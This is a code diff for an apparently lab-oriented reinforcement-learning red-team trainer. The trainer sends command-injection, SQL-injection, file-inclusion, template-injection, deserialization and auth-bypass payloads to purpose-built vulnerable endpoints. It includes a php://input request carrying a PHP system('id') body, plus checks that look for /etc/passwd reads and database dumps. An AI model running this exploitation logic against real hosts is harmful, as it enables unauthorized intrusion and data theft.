@@ -105,6 +105,14 @@ async def discover_endpoints(target, port):
     """Discover live endpoints on the target for curriculum training."""
     from tools.red.web_exploit import _http_request
     endpoints = [
+        # Curriculum-specific targets (deployed by deploy_curriculum.py)
+        '/cgi-bin/exec', '/cgi-bin/filtered',   # CMDi targets
+        '/sqli.php',                             # SQLi target
+        '/lfi.php',                              # LFI/path traversal target
+        '/ssti.php',                             # SSTI target
+        '/deser.php',                            # Deserialization target
+        '/auth.php',                             # Auth bypass target
+        # Legacy targets (may or may not exist)
         '/', '/cgi-bin/', '/cgi-bin/health', '/cgi-bin/status',
         '/cgi-bin/admin_panel', '/cgi-bin/nettools', '/cgi-bin/.debug',
         '/ping.php', '/lookup.php', '/page.php', '/view.php', '/api.php',
@@ -147,19 +155,21 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
     if live_endpoints is None:
         live_endpoints = await discover_endpoints(target, port)
 
-    # Filter to endpoints likely relevant to this specialist
-    # CGI endpoints for cmdi, .php for path/ssti/deser, api for deser/auth
-    relevant_eps = list(live_endpoints.keys())
-    if technique.specialist == 'cmdi':
-        relevant_eps = [e for e in relevant_eps if 'cgi-bin' in e or '.php' in e] or relevant_eps[:5]
-    elif technique.specialist == 'path':
-        relevant_eps = [e for e in relevant_eps if '.php' in e] or relevant_eps[:5]
-    elif technique.specialist == 'sqli':
-        relevant_eps = [e for e in relevant_eps if '.php' in e or 'api' in e] or relevant_eps[:5]
-    elif technique.specialist == 'ssti':
-        relevant_eps = [e for e in relevant_eps if '.php' in e or 'view' in e or 'page' in e] or relevant_eps[:5]
-    elif technique.specialist == 'deser':
-        relevant_eps = [e for e in relevant_eps if 'api' in e or '.php' in e] or relevant_eps[:5]
+    # Map each specialist to its PURPOSE-BUILT vulnerable endpoint
+    # These were deployed by deploy_curriculum.py
+    SPECIALIST_ENDPOINTS = {
+        'cmdi':  ['/cgi-bin/exec', '/cgi-bin/filtered'],
+        'sqli':  ['/sqli.php'],
+        'path':  ['/lfi.php'],
+        'ssti':  ['/ssti.php'],
+        'deser': ['/deser.php'],
+        'auth':  ['/auth.php'],
+        'brute': [],  # Service exploits, not web endpoints
+    }
+    relevant_eps = SPECIALIST_ENDPOINTS.get(technique.specialist, [])
+    # Add any discovered endpoints as fallbacks
+    relevant_eps += [e for e in live_endpoints.keys() if e not in relevant_eps]
+    relevant_eps = relevant_eps[:8]  # Don't try more than 8
 
     # Build context for neural Q-learner
     ctx = AttackContext(target=target, port=port, endpoints=relevant_eps)
@@ -183,35 +193,141 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
     successes = 0
     attempts = 0
 
-    # ── Test each payload for this technique ──
+    # ── Specialist-specific payload delivery ──
+    # Each endpoint needs payloads delivered differently:
+    #   CMDi: ?cmd=PAYLOAD (direct injection)
+    #   SQLi: ?id=PAYLOAD or ?search=PAYLOAD (SQL context)
+    #   Path: ?file=PAYLOAD (path/URL context)
+    #   SSTI: ?name=PAYLOAD (template context)
+    #   Deser: ?action=debug&data=PAYLOAD (base64 serialized)
+    #   Auth: ?action=admin&PAYLOAD (structured params)
+    #   Brute: Network socket connections (not HTTP params)
+
     for payload in technique.payloads[:10]:
         if not payload:
             continue
         attempts += 1
 
+        # Build the right URL for this specialist + payload
         for ep in relevant_eps[:5]:
             for param in params[:5]:
                 try:
-                    enc = urllib.parse.quote(payload)
-                    st, body, _ = await _http_request(target, port, f'{ep}?{param}={enc}', timeout=5)
+                    # Special handling per specialist type
+                    if technique.specialist == 'deser' and ep == '/deser.php':
+                        # Deserialization needs base64-encoded data via action=debug
+                        import base64
+                        if not payload.startswith('O:') and not payload.startswith('{'):
+                            continue
+                        b64 = base64.b64encode(payload.encode()).decode()
+                        enc = urllib.parse.quote(b64)
+                        url = f'{ep}?action=debug&data={enc}'
+                    elif technique.specialist == 'auth' and ep == '/auth.php':
+                        # Auth endpoints need structured params
+                        if ':' in payload:
+                            user, pwd = payload.split(':', 1)
+                            url = f'{ep}?action=default&user={urllib.parse.quote(user)}&pass={urllib.parse.quote(pwd)}'
+                        elif '=' in payload:
+                            url = f'{ep}?action=admin&{payload}'
+                        else:
+                            enc = urllib.parse.quote(payload)
+                            url = f'{ep}?action=admin&{param}={enc}'
+                    elif technique.specialist == 'ssti' and ep == '/ssti.php':
+                        # SSTI payloads go into template context
+                        enc = urllib.parse.quote(payload)
+                        url = f'{ep}?name={enc}'
+                    elif technique.specialist == 'sqli' and ep == '/sqli.php':
+                        # SQLi — use search param (string context, works with most payloads)
+                        enc = urllib.parse.quote(payload)
+                        url = f'{ep}?search={enc}'
+                    elif technique.specialist == 'path' and ep == '/lfi.php':
+                        # Path payloads go into file param
+                        enc = urllib.parse.quote(payload)
+                        url = f'{ep}?file={enc}'
+                    else:
+                        enc = urllib.parse.quote(payload)
+                        url = f'{ep}?{param}={enc}'
+
+                    # Handle php://input (needs POST body)
+                    if 'php://input' in payload:
+                        st, body, _ = await _http_request(target, port,
+                            f'{ep}?file=php://input', method='POST',
+                            body="<?php system('id'); ?>", timeout=5,
+                            headers={'Content-Type': 'application/x-www-form-urlencoded'})
+                    else:
+                        st, body, _ = await _http_request(target, port, url, timeout=5)
+
                     rce = 'uid=' in body and 'gid=' in body
                     fitness = score_response(st, body)
 
+                    # Specialist-specific success detection
+                    # Not everything is RCE — SQLi success is data extraction,
+                    # Auth success is getting admin access, etc.
+                    specialist_success = rce
+                    if not specialist_success:
+                        if technique.specialist == 'sqli':
+                            # SQLi success: data extraction, error disclosure, or auth bypass
+                            specialist_success = (
+                                ('admin' in body and ('user' in body.lower() or 'role' in body.lower())) or
+                                'flag_user' in body or
+                                'Sup3r' in body or  # password from DB
+                                'information_schema' in body.lower() or
+                                ('Error' in body and ('mysql' in body.lower() or 'syntax' in body.lower())) or
+                                ('| admin' in body) or  # Data dump format
+                                body.count('<pre>') >= 3  # Multiple rows returned (data dump)
+                            )
+                            if specialist_success:
+                                fitness = max(fitness, 0.8)
+                        elif technique.specialist == 'auth':
+                            # Auth success: admin access, token, or authenticated response
+                            specialist_success = (
+                                'admin_access' in body or
+                                'authenticated' in body.lower() and 'true' in body.lower() or
+                                'token' in body.lower() and '"eyJ' in body or
+                                'CURRAHEE' in body
+                            )
+                            if specialist_success:
+                                fitness = max(fitness, 0.9)
+                        elif technique.specialist == 'path':
+                            # Path success: file read (not just RCE)
+                            specialist_success = (
+                                rce or
+                                ('root:' in body and '/bin/' in body) or  # /etc/passwd read
+                                'PD9waH' in body  # base64 PHP source
+                            )
+                            if specialist_success and not rce:
+                                fitness = max(fitness, 0.9)
+                        elif technique.specialist == 'ssti':
+                            # SSTI success: math evaluation or code execution
+                            specialist_success = (
+                                rce or
+                                ('49' in body and '7*7' not in body) or  # {{7*7}} = 49
+                                'config' in body.lower() or
+                                '__class__' in body
+                            )
+                            if specialist_success and not rce:
+                                fitness = max(fitness, 0.7)
+                        elif technique.specialist == 'deser':
+                            # Deser success: RCE or class instantiation evidence
+                            specialist_success = (
+                                rce or
+                                'uid=' in body or  # Command executed via __destruct
+                                'AdminAction' in body
+                            )
+
                     # Update BOTH neural DQN and legacy Q-table
                     state = spec.get_specialist_state_key(ctx)
-                    reward = 10.0 if rce else fitness * 5 - 1
-                    # Neural DQN update
+                    reward = 10.0 if specialist_success else fitness * 5 - 1
                     spec.neural_q.update(state, technique.category, reward, state,
-                                         done=rce, context={'endpoints': relevant_eps})
-                    # Legacy Q-table update
+                                         done=specialist_success, context={'endpoints': relevant_eps})
                     spec.update_q_value(state, technique.category, reward, state)
 
-                    if rce:
+                    if specialist_success:
                         successes += 1
-                        print(f'      \033[92m✓ RCE with payload on {ep}?{param}=\033[0m', flush=True)
+                        label = 'RCE' if rce else 'SUCCESS'
+                        print(f'      \033[92m✓ {label} with payload on {url[:60]}\033[0m', flush=True)
                         break
                     elif fitness > 0.3:
-                        print(f'      \033[93m~ Partial ({fitness:.1f}) on {ep}?{param}=\033[0m', flush=True)
+                        print(f'      \033[93m~ Partial ({fitness:.1f}) on {url[:60]}\033[0m', flush=True)
                 except:
                     pass
             if successes > 0:
@@ -308,18 +424,20 @@ async def run_curriculum(specialist_filter=None, resume=False, target='44.222.18
     session_failed = 0
     start_time = time.time()
 
-    # ── Map specialist domains to target difficulty levels ──
-    # Each specialist needs a target that has its type of vulnerability.
-    # We deploy the right target before training each specialist's techniques.
-    SPECIALIST_TO_TARGET = {
-        'cmdi': 'easy',          # Direct command injection on /cgi-bin/health
-        'sqli': 'mysql',         # MySQL target for SQLi techniques
-        'path': 'php_hard',      # PHP LFI target for path traversal
-        'ssti': 'php_medium',    # PHP with possible injection
-        'deser': 'php_insane',   # PHP deserialization target
-        'auth': 'medium',        # Auth bypass on /cgi-bin/admin_panel
-        'brute': 'redis',        # Redis/FTP/MySQL service exploits
-    }
+    # All curriculum targets are deployed simultaneously via deploy_curriculum.py
+    # No need to redeploy per specialist — all endpoints available at once.
+    # Specialist-specific endpoints:
+    #   cmdi:  /cgi-bin/exec, /cgi-bin/filtered
+    #   sqli:  /sqli.php
+    #   path:  /lfi.php
+    #   ssti:  /ssti.php
+    #   deser: /deser.php
+    #   auth:  /auth.php
+    #   brute: Redis:6379, MySQL:3306, FTP:21
+
+    # Discover all endpoints once
+    live_endpoints = await discover_endpoints(target, port)
+    print(f'  \033[90mDiscovered {len(live_endpoints)} live endpoints\033[0m', flush=True)
 
     # Group by specialist
     by_specialist = {}
@@ -329,23 +447,6 @@ async def run_curriculum(specialist_filter=None, resume=False, target='44.222.18
     for sid, techs in sorted(by_specialist.items()):
         print(f'\n  \033[96m▶ {sid.upper()} SPECIALIST ({len(techs)} techniques)\033[0m', flush=True)
         print(f'  {"─"*55}', flush=True)
-
-        # Deploy the right target for this specialist
-        target_level = SPECIALIST_TO_TARGET.get(sid, 'easy')
-        print(f'  \033[90mDeploying {target_level} target for {sid}...\033[0m', flush=True)
-        try:
-            import subprocess
-            subprocess.run(
-                ['python3', 'data/target_levels.py', target_level],
-                capture_output=True, timeout=45, cwd=str(Path(__file__).parent.parent)
-            )
-            await asyncio.sleep(3)  # Let target settle
-        except Exception as e:
-            print(f'  \033[91mDeploy failed: {e}\033[0m', flush=True)
-
-        # Discover endpoints on the deployed target
-        live_endpoints = await discover_endpoints(target, port)
-        print(f'  \033[90mFound {len(live_endpoints)} live endpoints\033[0m', flush=True)
 
         for i, technique in enumerate(techs):
             result = await train_technique(
